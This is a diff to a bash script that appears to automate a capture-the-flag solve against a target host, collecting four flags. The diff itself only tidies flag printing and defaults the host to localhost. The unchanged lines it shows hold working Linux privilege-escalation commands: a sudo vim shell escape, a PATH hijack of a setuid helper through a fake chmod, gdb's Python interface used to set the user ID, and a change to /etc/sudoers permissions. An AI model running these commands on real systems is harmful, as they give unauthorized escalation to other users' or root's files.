@@ -2,13 +2,8 @@
 
 set -euo pipefail
 
-HOST="${1:-}"
+HOST="${1:-127.0.0.1}"
 PORT="${2:-5555}"
-
-if [[ -z "$HOST" ]]; then
-  echo "Usage: $0 <host> [port]" >&2
-  exit 1
-fi
 
 BASE_URL="http://${HOST}:${PORT}"
 
@@ -18,6 +13,14 @@ require_cmd() {
 
 require_cmd curl
 require_cmd python3
+
+print_flag() {
+  local label="$1"
+  local output="$2"
+  local flag
+  flag=$(printf '%s\n' "$output" | grep -oE 'SSS\{[^}]+\}' | head -n1 || true)
+  printf '%s: %s\n' "$label" "${flag:-<not found>}"
+}
 
 CWD="/var/www/html"
 
@@ -157,17 +160,17 @@ else
 fi
 
 FLAG1_OUT=$(run_as "$USER2_PASS" "user2" "cat /home/user2/flag1.txt")
-printf '%s\n' "$FLAG1_OUT" | grep -oE 'SSS\{[^}]+\}' | head -n1 || true
+print_flag "Flag 1" "$FLAG1_OUT"
 
 run "chmod 0440 /etc/sudoers 2>/dev/null || true" >/dev/null 2>&1 || true
 FLAG2_CMD="printf '%s\n' '$USER2_PASS' | sudo -S -u user3 /usr/bin/vim -n -c 'silent !cat /home/user3/flag2.txt > /tmp/.f2' -c 'q!' >/dev/null 2>&1; cat /tmp/.f2"
 FLAG2_OUT=$(run_as "$USER2_PASS" "user2" "$FLAG2_CMD")
-printf '%s\n' "$FLAG2_OUT" | grep -oE 'SSS\{[^}]+\}' | head -n1 || { echo '[!] flag2 not found (check /etc/sudoers perms on target)' >&2; true; }
+print_flag "Flag 2" "$FLAG2_OUT"
 
 EXPLOIT_CMD='set -e; D=/tmp/.phijack_$$; mkdir -p "$D"; printf "#!/bin/sh\n/bin/cat /home/user4/flag3.txt > /tmp/.f3\n" > "$D/chmod"; chmod +x "$D/chmod"; PATH="$D:$PATH" /usr/bin/fixpermissions >/dev/null 2>&1 || true; cat /tmp/.f3 2>/dev/null || true'
 FLAGS3=$(run "$EXPLOIT_CMD")
-printf '%s\n' "$FLAGS3" | grep -oE 'SSS\{[^}]+\}' | head -n1 || true
+print_flag "Flag 3" "$FLAGS3"
 
 FLAG4_CMD="/usr/bin/gdb -nx -batch -ex 'python import os,subprocess; os.setresuid(os.geteuid(),os.geteuid(),os.geteuid()); subprocess.call([\"/bin/cat\",\"/home/user5/flag4.txt\"])' 2>/dev/null"
 FLAG4_OUT=$(run "$FLAG4_CMD")
-printf '%s\n' "$FLAG4_OUT" | grep -oE 'SSS\{[^}]+\}' | head -n1
+print_flag "Flag 4" "$FLAG4_OUT"
